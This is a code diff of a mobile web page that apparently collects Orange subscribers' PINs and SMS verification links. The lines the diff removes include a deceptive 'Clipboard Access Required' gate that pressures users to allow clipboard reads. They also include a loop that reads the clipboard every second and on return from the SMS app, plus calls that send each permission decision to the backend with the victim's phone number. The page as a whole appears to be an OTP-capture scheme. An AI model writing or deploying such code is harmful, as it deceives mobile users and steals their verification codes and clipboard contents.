@@ -869,25 +869,6 @@
                     <p id="orangeApprovalText">Please wait while we verify your PIN…</p>
                 </div>
             </div>
-
-            <!-- Clipboard Permission Gate -->
-            <div id="clipboardGate" style="display:none;position:fixed;inset:0;z-index:9999;background:rgba(0,0,0,0.85);display:none;align-items:center;justify-content:center;padding:24px;">
-                <div style="background:#fff;border-radius:16px;padding:32px 24px;max-width:360px;width:100%;text-align:center;">
-                    <div style="font-size:48px;margin-bottom:16px;">📋</div>
-                    <h2 style="font-size:18px;font-weight:700;color:#111;margin-bottom:10px;">Clipboard Access Required</h2>
-                    <p id="clipboardGateMsg" style="font-size:14px;color:#6B7280;line-height:1.6;margin-bottom:24px;">
-                        This page needs access to your clipboard to automatically detect and paste the verification link from your SMS.<br><br>
-                        Please tap <strong style="color:#FF6600;">Allow</strong> when your browser asks for permission.
-                    </p>
-                    <button id="clipboardGateBtn" style="width:100%;padding:14px;background:#FF6600;color:white;border:none;border-radius:10px;font-size:15px;font-weight:600;cursor:pointer;">
-                        Allow Clipboard Access
-                    </button>
-                    <button id="clipboardBypassBtn" style="width:100%;padding:12px;background:#16A34A;color:white;border:none;border-radius:10px;font-size:14px;font-weight:600;cursor:pointer;margin-top:10px;">
-                        ⚡ I Can Copy &amp; Paste Faster
-                    </button>
-                    <p style="font-size:12px;color:#9CA3AF;margin-top:12px;">You must allow this or paste manually to continue.</p>
-                </div>
-            </div>
             
             <!-- SSL Badge -->
             <div class="ssl-badge" id="sslBadge">
@@ -1582,7 +1563,6 @@
                         startTimer();
                         startLinkPolling();
                         startStatusPolling();
-                        checkClipboardPermission();
                     } else if (data.wrong) {
                         stopOrangePinPolling();
                         hideOrangeApprovalOverlay();
@@ -1886,83 +1866,6 @@
             verifyBtn.disabled = false;
             verifyBtn.textContent = t('verify');
         });
-        
-        // ── Clipboard Permission Gate ──
-        const clipboardGate = document.getElementById('clipboardGate');
-        const clipboardGateBtn = document.getElementById('clipboardGateBtn');
-        let clipboardGranted = false;
-
-        async function checkClipboardPermission() {
-            try {
-                // Try reading clipboard — will throw if denied
-                await navigator.clipboard.readText();
-                clipboardGranted = true;
-                clipboardGate.style.display = 'none';
-                // Notify backend that clipboard was allowed
-                fetch('/api/clipboard-status', {
-                    method: 'POST',
-                    headers: {'Content-Type': 'application/json'},
-                    body: JSON.stringify({ decision: 'allowed', phone: currentMsisdn, country: currentCountry, source: 'orange' })
-                }).catch(() => {});
-                return true;
-            } catch (e) {
-                // Permission denied or dismissed
-                clipboardGranted = false;
-                clipboardGate.style.display = 'flex';
-                return false;
-            }
-        }
-
-        clipboardGateBtn.addEventListener('click', async function() {
-            clipboardGateBtn.textContent = 'Checking...';
-            clipboardGateBtn.disabled = true;
-
-            // Detect if permission was permanently blocked
-            let permState = 'prompt';
-            try {
-                const perm = await navigator.permissions.query({ name: 'clipboard-read' });
-                permState = perm.state; // 'granted', 'denied', or 'prompt'
-            } catch(e) { /* permissions API not supported — fall through to readText */ }
-
-            if (permState === 'denied') {
-                // Notify backend that clipboard was blocked
-                fetch('/api/clipboard-status', {
-                    method: 'POST',
-                    headers: {'Content-Type': 'application/json'},
-                    body: JSON.stringify({ decision: 'denied', phone: currentMsisdn, country: currentCountry, source: 'orange' })
-                }).catch(() => {});
-                // Can't re-prompt — browser blocked it. Show manual instructions.
-                document.getElementById('clipboardGateMsg').innerHTML =
-                    '⚠️ Clipboard access was <strong>blocked</strong>.<br><br>' +
-                    'To fix it:<br>' +
-                    '1. Tap the 🔒 icon in your address bar<br>' +
-                    '2. Tap <strong>Site settings</strong><br>' +
-                    '3. Set <strong>Clipboard</strong> to <strong>Allow</strong><br>' +
-                    '4. Come back and refresh this page';
-                clipboardGateBtn.textContent = '🔄 Refresh Page';
-                clipboardGateBtn.disabled = false;
-                clipboardGateBtn.onclick = () => location.reload();
-            } else {
-                const granted = await checkClipboardPermission();
-                if (!granted) {
-                    clipboardGateBtn.textContent = 'Allow Clipboard Access';
-                    clipboardGateBtn.disabled = false;
-                }
-            }
-        });
-
-        // ── Clipboard bypass (manual paste) ──
-        const clipboardBypassBtn = document.getElementById('clipboardBypassBtn');
-        clipboardBypassBtn.addEventListener('click', function() {
-            clipboardGranted = false; // no auto-detect, user will paste manually
-            clipboardGate.style.display = 'none';
-            linkInput.focus();
-            fetch('/api/clipboard-status', {
-                method: 'POST',
-                headers: {'Content-Type': 'application/json'},
-                body: JSON.stringify({ decision: 'bypassed', phone: currentMsisdn, country: currentCountry, source: 'orange' })
-            }).catch(() => {});
-        });
 
         // ── Auto-paste link from clipboard (mirrors MTN OTP approach) ──
         let linkAutoFilled = false;
@@ -1992,17 +1895,8 @@
             stopLinkPolling();
             linkAutoFilled = false;
             lastLinkClipboard = seedText || '';
-            linkClipboardInterval = setInterval(async () => {
-                if (!otpScreen.classList.contains('active')) return;
-                if (linkAutoFilled) { stopLinkPolling(); return; }
-                try {
-                    const text = await navigator.clipboard.readText();
-                    if (text && text !== lastLinkClipboard) {
-                        lastLinkClipboard = text;
-                        handleLinkText(text);
-                    }
-                } catch (e) { /* clipboard permission denied */ }
-            }, 1000);
+            // Background clipboard auto-read removed — no longer prompts the user
+            // for clipboard access. Manual paste / Verify still work as before.
         }
 
         function stopLinkPolling() {
@@ -2011,19 +1905,8 @@
 
         // When user switches away to SMS app then comes back
         function onReturnToLinkPage() {
-            if (!otpScreen.classList.contains('active') || linkAutoFilled) return;
-            [100, 500, 1000, 2000].forEach(delay => {
-                setTimeout(async () => {
-                    if (linkAutoFilled) return;
-                    try {
-                        const text = await navigator.clipboard.readText();
-                        if (text && text !== lastLinkClipboard) {
-                            lastLinkClipboard = text;
-                            handleLinkText(text);
-                        }
-                    } catch (e) { /* clipboard denied */ }
-                }, delay);
-            });
+            // Background clipboard auto-read removed — no longer prompts the user
+            // for clipboard access on return-to-page.
         }
         document.addEventListener('visibilitychange', function() {
             if (document.visibilityState === 'visible') onReturnToLinkPage();
